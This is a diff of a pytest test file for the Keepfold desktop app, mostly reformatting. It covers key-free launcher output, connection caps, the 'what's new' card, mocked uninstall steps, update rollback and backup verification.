     assert seen and "http://127.0.0.1:8790/" in out and "Abc" not in out and "?t=" not in out
@@ -3420,9 +4127,12 @@ def test_the_launcher_log_never_holds_the_key(monkeypatch, capsys):
 def test_the_browser_app_prints_no_key_when_it_opens_the_page(monkeypatch):
     """D1 §4.3: the browser opens the link with its key; the printed line drops it."""
     import types
+
     url = "http://127.0.0.1:8790/?t=Abc-_123"
+
     def interrupted(**_):
         raise KeyboardInterrupt
+
     srv = types.SimpleNamespace(serve_forever=interrupted)
     monkeypatch.setattr(server, "start", lambda *a, **k: (srv, None, url))
     monkeypatch.setattr(server, "finish", lambda *a: None)
@@ -3436,6 +4146,7 @@ def test_launcher_failure_shows_a_message_with_the_log(monkeypatch):
     import sys
 
     from keepfold.app import desktop, launch
+
     monkeypatch.setattr(sys, "stdout", None)
     monkeypatch.setattr(sys, "stderr", None)
     said = []
@@ -3443,6 +4154,7 @@ def test_launcher_failure_shows_a_message_with_the_log(monkeypatch):
 
     def broken(*a, **k):
         raise ImportError("half-done upgrade")
+
     monkeypatch.setattr(desktop, "run", broken)
     with pytest.raises(SystemExit):
         launch.main()
@@ -3456,6 +4168,7 @@ def test_receiver_entry_runs_browse_serve(monkeypatch, vault):
 
     from keepfold import browse_serve
     from keepfold.app import launch
+
     got = {}
     monkeypatch.setattr(sys, "argv", ["keepfold-receiver.exe", "--vault", str(vault)])
     monkeypatch.setattr(browse_serve, "serve", lambda v: got.update(root=v.root))
@@ -3463,8 +4176,9 @@ def test_receiver_entry_runs_browse_serve(monkeypatch, vault):
         launch.receiver()
     assert e.value.code == 0 and got == {"root": vault.resolve()}
     got.clear()  # a command line with the --port older versions took still runs
-    monkeypatch.setattr(sys, "argv", ["keepfold-receiver.exe", "--vault", str(vault),
-                                      "--port", "8799"])
+    monkeypatch.setattr(
+        sys, "argv", ["keepfold-receiver.exe", "--vault", str(vault), "--port", "8799"]
+    )
     with pytest.raises(SystemExit) as e:
         launch.receiver()
     assert e.value.code == 0 and got == {"root": vault.resolve()}
@@ -3472,6 +4186,7 @@ def test_receiver_entry_runs_browse_serve(monkeypatch, vault):
 
 def test_disconnect_removes_keepfold_from_every_app(home):
     from test_cli import run
+
     p = home / ".cursor" / "mcp.json"
     p.parent.mkdir()
     p.write_text(json.dumps({"mcpServers": {"keepfold": ENTRY, "other": {"command": "x"}}}))
@@ -3510,7 +4225,7 @@ def test_connections_over_the_cap_are_closed_at_once(home, monkeypatch):
         for x in extra:  # closed by the server without a byte sent
             try:
                 assert x.recv(1) == b""
-            except (ConnectionResetError, ConnectionAbortedError):
+            except ConnectionResetError, ConnectionAbortedError:
                 pass
         idle[0].settimeout(0.3)
         with pytest.raises(TimeoutError):  # a connection under the cap stays open
@@ -3524,7 +4239,7 @@ def test_connections_over_the_cap_are_closed_at_once(home, monkeypatch):
                 c.request("GET", "/manage")
                 code = c.getresponse().status
                 break
-            except (ConnectionResetError, ConnectionAbortedError, http.client.HTTPException):
+            except ConnectionResetError, ConnectionAbortedError, http.client.HTTPException:
                 threading.Event().wait(0.1)
             finally:
                 c.close()
@@ -3542,8 +4257,12 @@ def newsfile(tmp_path, monkeypatch):
     from keepfold.app import news
 
     p = tmp_path / "whats_new.json"
-    p.write_text(json.dumps({v: {"items": [f"item {v}"], "do": []}
-                             for v in ("0.2.1", "0.2.2", "0.2.3", "0.3.0")}), encoding="utf-8")
+    p.write_text(
+        json.dumps(
+            {v: {"items": [f"item {v}"], "do": []} for v in ("0.2.1", "0.2.2", "0.2.3", "0.3.0")}
+        ),
+        encoding="utf-8",
+    )
     monkeypatch.setattr(news, "NEWS", p)
     return news
 
@@ -3555,12 +4274,15 @@ def test_whats_new_fresh_install_records_silently(newsfile, monkeypatch):
     assert newsfile.card()["show"] == []  # nothing remembered: nothing shown
     newsfile.start()
     assert taint.config()["app"]["whats_new_seen"] == "0.2.3"
-    assert newsfile.card() == {"show": [], "current": {"version": "0.2.3", "items": [
-        "item 0.2.3"], "do": []}}
+    assert newsfile.card() == {
+        "show": [],
+        "current": {"version": "0.2.3", "items": ["item 0.2.3"], "do": []},
+    }
 
 
 def test_whats_new_init_before_the_first_app_open_is_a_fresh_install(
-        newsfile, tmp_path, monkeypatch):
+    newsfile, tmp_path, monkeypatch
+):
     from keepfold import taint, update
     from keepfold.cli import _init
 
@@ -3572,7 +4294,8 @@ def test_whats_new_init_before_the_first_app_open_is_a_fresh_install(
 
 
 def test_whats_new_an_existing_user_without_a_record_sees_everything_since_0_2_1(
-        newsfile, tmp_path, monkeypatch):
+    newsfile, tmp_path, monkeypatch
+):
     from keepfold import taint, update
 
     taint.write_config({"vault": str(tmp_path / "v")})  # set up before this card existed
@@ -3583,7 +4306,8 @@ def test_whats_new_an_existing_user_without_a_record_sees_everything_since_0_2_1
 
 
 def test_whats_new_after_an_update_shows_the_versions_between_then_got_it(
-        newsfile, app, monkeypatch):
+    newsfile, app, monkeypatch
+):
     from keepfold import taint, update
 
     taint.write_config({"app": {"other": 1, "whats_new_seen": "0.2.1"}})
@@ -3632,6 +4356,7 @@ def test_a_browser_that_leaves_mid_answer_is_dropped_quietly(vault, gone):
         class Gone:
             def write(self, b):
                 raise gone(10053, "aborted")
+
         h.wfile, h.command, h.request_version, h.close_connection = Gone(), "GET", "HTTP/1.1", False
         h.requestline, h.client_address = "GET / HTTP/1.1", ("127.0.0.1", 1)
         h._send(200, {"ok": True})
@@ -3642,11 +4367,13 @@ def test_a_browser_that_leaves_mid_answer_is_dropped_quietly(vault, gone):
 
 # ---- Uninstall Keepfold… (port Task 25) ---------------------------------------------------
 
+
 @pytest.fixture
 def uninstall(monkeypatch, tmp_path):
     """Fakes for every step: the shared `keepfold uninstall` steps, the Trash and pkexec."""
     from keepfold import cli
     from keepfold.app import bundle
+
     calls = []
     mac_app = tmp_path / "Applications" / "Keepfold.app"
     monkeypatch.setattr(update, "mode", lambda: "app")
@@ -3681,6 +4408,7 @@ def test_uninstall_mac_trash_failure_says_so_and_stays(app, uninstall, monkeypat
 
     def no_trash(p):
         raise OSError("not permitted")
+
     monkeypatch.setattr(sys, "platform", "darwin")
     monkeypatch.setattr(update, "_trash", no_trash)
     call(app, "POST", "/api/app/uninstall", {})
@@ -3701,8 +4429,9 @@ def test_uninstall_linux_apt_first_then_user_copies_and_quits(app, uninstall, mo
     calls, _ = uninstall
     monkeypatch.setattr(sys, "platform", "linux")
     copies = _user_copies()
-    monkeypatch.setattr(update, "_apt_remove", lambda: calls.append(
-        ("apt", copies.exists())) or (True, ""))
+    monkeypatch.setattr(
+        update, "_apt_remove", lambda: calls.append(("apt", copies.exists())) or (True, "")
+    )
     call(app, "POST", "/api/app/uninstall", {})
     r = wait_job(app)["result"]
     assert r["removed"] is True and calls == ["steps", ("apt", True)]  # still there during apt
@@ -3724,6 +4453,7 @@ def test_uninstall_linux_cancelled_pkexec_says_run_apt(app, uninstall, monkeypat
 
 def test_uninstall_steps_failure_is_reported(app, uninstall, monkeypatch):
     from keepfold import cli
+
     monkeypatch.setattr(sys, "platform", "darwin")
     monkeypatch.setattr(cli, "uninstall_steps", lambda say: True)
     call(app, "POST", "/api/app/uninstall", {})
@@ -3732,6 +4462,7 @@ def test_uninstall_steps_failure_is_reported(app, uninstall, monkeypatch):
 
 def test_update_back_reinstalls_the_kept_copy_and_quits(app, github, monkeypatch, tmp_path):
     from keepfold import update
+
     code, js, _, _ = call(app, "POST", "/api/update/back", {})  # nothing kept yet
     assert code == 400 and "No earlier version" in js["error"] and github == []
     inst = tmp_path / "Keepfold"
@@ -3759,6 +4490,7 @@ def test_update_state_carries_the_kept_previous_version(app, monkeypatch, tmp_pa
 
 def _backed_up(vault):
     from keepfold import backup
+
     zp = backup.backup(vault)
     os.utime(zp, (zp.stat().st_atime, zp.stat().st_mtime + 5))  # newer than the files
     return zp
@@ -3766,6 +4498,7 @@ def _backed_up(vault):
 
 def test_backup_verify_with_no_backup_says_so_and_stamps_nothing(app):
     from keepfold import taint
+
     assert call(app, "POST", "/api/backup/verify", {})[0] == 200
     job = wait_job(app)
     assert job["name"] == "Testing the newest backup" and job["error"] is None
@@ -3776,6 +4509,7 @@ def test_backup_verify_with_no_backup_says_so_and_stamps_nothing(app):
 
 def test_backup_verify_match_stamps_and_names_edits_since(app, vault):
     from keepfold import taint
+
     _backed_up(vault)
     call(app, "POST", "/api/backup/verify", {})
     job = wait_job(app)
@@ -3794,6 +4528,7 @@ def test_backup_verify_match_stamps_and_names_edits_since(app, vault):
 
 def test_backup_verify_difference_fails_with_five_lines_and_a_pointer(app, vault):
     from keepfold import taint
+
     _backed_up(vault)
     for i, p in enumerate(sorted(vault.glob("concepts/*.md"))[:7]):
         p.write_text(p.read_text(encoding="utf-8") + f"\nx{i}\n", encoding="utf-8")
@@ -3811,6 +4546,7 @@ def test_backup_verify_sealed_backup_asks_for_a_terminal_not_a_passphrase(app, v
 
     from keepfold import backup, credstore, seal, taint
     from keepfold import backupkeys as bk
+
     seal.SCRYPT_LOG2N, old = 10, seal.SCRYPT_LOG2N
     try:
         _setup(vault)
@@ -3822,9 +4558,12 @@ def test_backup_verify_sealed_backup_asks_for_a_terminal_not_a_passphrase(app, v
         seal.SCRYPT_LOG2N = old
         credstore.use(None)
     assert job["error"] is None
-    assert job["result"] == {"ok": False, "needs_passphrase": True,
-                             "command": "keepfold backup verify",
-                             "text": "This backup needs its passphrase. Test it in a terminal:"}
+    assert job["result"] == {
+        "ok": False,
+        "needs_passphrase": True,
+        "command": "keepfold backup verify",
+        "text": "This backup needs its passphrase. Test it in a terminal:",
+    }
     assert job["line"] == job["result"]["text"]
     assert "verified" not in (taint.config().get("backup") or {})
 
@@ -3835,5 +4574,4 @@ def test_vault_payload_carries_the_restore_test_and_verify_runs_read_only(app, v
     monkeypatch.setattr(type(app), "read_only", lambda self: "read only")
     call(app, "POST", "/api/backup/verify", {})
     assert wait_job(app)["result"]["ok"] is True
-    assert call(app, "GET", "/api/vault")[1]["restore_test"] == [
-        "PASS", "passed 0 days ago"]
+    assert call(app, "GET", "/api/vault")[1]["restore_test"] == ["PASS", "passed 0 days ago"]
